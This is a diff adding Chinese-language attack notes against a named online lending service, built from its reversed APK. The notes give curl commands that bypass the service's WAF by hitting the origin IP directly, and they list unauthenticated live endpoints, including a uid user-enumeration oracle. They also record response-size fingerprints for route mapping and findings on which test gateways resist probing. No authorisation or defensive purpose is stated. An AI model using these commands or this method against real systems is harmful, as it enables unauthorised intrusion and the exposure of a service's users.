@@ -1,0 +1,37 @@
+# 前置知识（来自 APK 逆向，intent 2028/2024）
+RN bundle 环境配置：
+- online: host=https://pluto.shurongdai.cn, sporeHost=https://user.shurongdai.cn:8443, orionHost=https://orion.shurongdai.cn:8443, webHost=<tag>.shurongdai.cn/Kaku
+- daily: host=https://dymapi.shurongdai.cn/<kakuTag(默认d1)>, sporeHost=orionHost=https://dymapi.shurongdai.cn, walletWeb=https://dym.shurongdai.cn/wallet
+- stage: host=https://stage-api.shurongdai.cn/<kakuTag(默认stage1)>/solar_pluto, sporeHost=stage-api/<S(默认daily1)>/spore-web, orionHost=stage-api/<E(默认daily1)>, webHost=stage1.shurongdai.cn/Kaku
+
+# 源站直连绕 WAF（核心打法）
+user/orion.shurongdai.cn 双 A 记录：103.41.0.227（源站，无 WAF）+ 120.133.61.170（WAF m5 出口）。
+```bash
+# 走 WAF → 403(m5)
+curl -k --resolve user.shurongdai.cn:8443:120.133.61.170 -H "Content-Type: application/json" \
+  -d '{"uid":"1","appId":"17"}' https://user.shurongdai.cn:8443/spore/userCenter/checkSceneUser.do
+# 直连源站 → 200 业务 JSON
+curl -k --resolve user.shurongdai.cn:8443:103.41.0.227 -H "Content-Type: application/json" \
+  -d '{"uid":"1","appId":"17"}' https://user.shurongdai.cn:8443/spore/userCenter/checkSceneUser.do
+# Host 头方式（ffuf 等工具可用）
+curl -k -H "Host: user.shurongdai.cn" -H "Content-Type: application/json" \
+  -d '{"uid":"1","appId":"17"}' https://103.41.0.227:8443/spore/userCenter/checkSceneUser.do
+```
+
+# 已确认活端点（无需任何 token/签名）
+- POST JSON https://user.shurongdai.cn:8443/spore/userCenter/checkSceneUser.do  body {"uid":"1","appId":"17"}
+  → {"code":200,"message":"成功","data":false}（uid=1 命中真实用户）
+  → uid="test" → code 10001（用户不存在）＝用户枚举 oracle
+  → 空体 → 10002（参数校验）。POST form → 415；GET → 400。必须 POST+application/json。
+- GET https://orion.shurongdai.cn:8443/orion/stat/logging.do?data=%7B%7D&uid=1&channel=qxl_app&spm=17.1.2.0 → {"result":true}
+  （form POST 会 400+跳 rongshu.cn 错误页）
+
+# 路由指纹（判端点是否存在）
+- 404+4208B「系统升级中」SPA 兜底页 = 路径不存在（stage-api 与 8443 网关共用该兜底）
+- 502+552B nginx = location 存在、上游暂不可达（/spore /orion /wallet /solar_pluto /spore-web /orion-web 根路径均如此）
+- 403+1490B 含 "(m5)" = 命中 WAF 节点 .170；403+1492B 含 "(cydn)" = daily 测试网 WAF
+- spore 端点探测参考：getUserInfo.do/getUser.do/index.do GET→502(路由在)、POST→404/403
+
+# 判死结论（负面情报）
+- dymapi/dym/d1/stage1.shurongdai.cn（175.25.16.36，CNAME testenv.rongdns.com）：80/443 全路径、全 UA、全方法一律 403(cydn)，含已知正确路径 /d1/v1/index/uniteProduct —— 测试网关对公网全量拒绝（疑似出口 IP 白名单），暂无绕过手段，勿再重复铺量探测。
+- stage-api.shurongdai.cn（120.133.61.169，Server: BrWeb）：任意路径回「系统升级中」SPA 兜底（4208B）；/daily1/*、/daily1/solar_pluto/* 回 nginx 原生 403(548B)；/stage1/* 回 SPA。当前无可用 API 面。
